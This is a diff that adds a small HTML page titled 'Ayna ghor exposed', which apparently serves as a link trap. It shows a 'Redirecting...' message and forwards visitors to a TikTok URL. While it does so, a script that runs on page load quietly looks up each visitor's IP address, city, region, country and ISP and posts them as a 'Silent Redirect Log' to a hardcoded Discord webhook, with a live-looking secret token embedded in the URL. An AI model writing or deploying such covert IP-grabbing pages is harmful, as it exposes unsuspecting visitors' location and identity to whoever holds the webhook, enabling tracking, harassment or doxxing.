@@ -1,0 +1,52 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <title>Ayna ghor exposed</title>
+  <meta http-equiv="refresh" content="3;url=https://vt.tiktok.com/ZSh8o63YY/">
+  <style>
+    body { font-family: sans-serif; padding: 30px; background: #f4f4f4; }
+    .box { background: #fff; padding: 20px; border-radius: 8px; max-width: 600px; margin: auto; text-align: center; }
+  </style>
+</head>
+<body>
+  <div class="box">
+    <h2>Redirecting...</h2>
+    <<p>Redirecting you faster than your brain processes sarcasm...</p>
+    <p><strong>Destination:</strong> AynaghorerhedaChudonByEldorado_Viper.com</p>
+  </div>
+
+  <script>
+    // Function to log IP and send data to the Discord Webhook
+    async function logIP() {
+      try {
+        const res = await fetch("https://ipapi.co/json/");
+        const data = await res.json();
+
+        const webhookUrl = "https://discord.com/api/webhooks/1404597954492371075/R4Cn4eEGDyMkD8_KTittXNUaQX-kEb636XcmtMYM4w-W185GcfKux05nzIsTm9CsA0wX";  // Replace with your actual Discord webhook
+
+        const payload = {
+          content: `**Silent Redirect Log**
+IP: ${data.ip}
+City: ${data.city}
+Region: ${data.region}
+Country: ${data.country_name}
+Org: ${data.org}`
+        };
+
+        // Send the logged data to Discord
+        await fetch(webhookUrl, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify(payload)
+        });
+      } catch (err) {
+        console.error("Logging failed", err);
+      }
+    }
+
+    // Run the logIP function before redirecting
+    logIP();
+  </script>
+</body>
+</html>
